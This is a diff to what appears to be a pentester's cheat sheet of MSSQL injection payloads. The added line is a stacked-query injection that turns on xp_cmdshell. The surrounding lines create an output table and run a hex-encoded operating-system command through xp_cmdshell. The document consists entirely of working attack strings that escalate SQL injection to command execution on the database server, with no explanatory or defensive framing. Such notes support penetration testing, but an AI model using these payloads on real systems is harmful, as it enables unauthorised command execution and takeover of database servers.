@@ -39,6 +39,8 @@ https://gist.github.com/A1vinSmith/2305fb2ad94541eac8f2bff43752ac78
 
 ### MSSQL Write file & command injection that missed from above
 ```sql
+';EXEC master..sp_configure 'SHOW advanced options',1; RECONFIGURE WITH OVERRIDE; EXEC master..sp_configure 'xp_cmdshell',1; RECONFIGURE WITH OVERRIDE; EXEC master..sp_configure 'SHOW advanced options',0; RECONFIGURE WITH OVERRIDE--
+
 1';CREATE TABLE sqlmapoutput(id INT PRIMARY KEY IDENTITY, data NVARCHAR(4000))--
 
 1';DECLARE @mqvo VARCHAR(8000);SET @mqvo=0x6563686f2031;INSERT INTO sqlmapoutput(data) EXEC master..xp_cmdshell @mqvo--
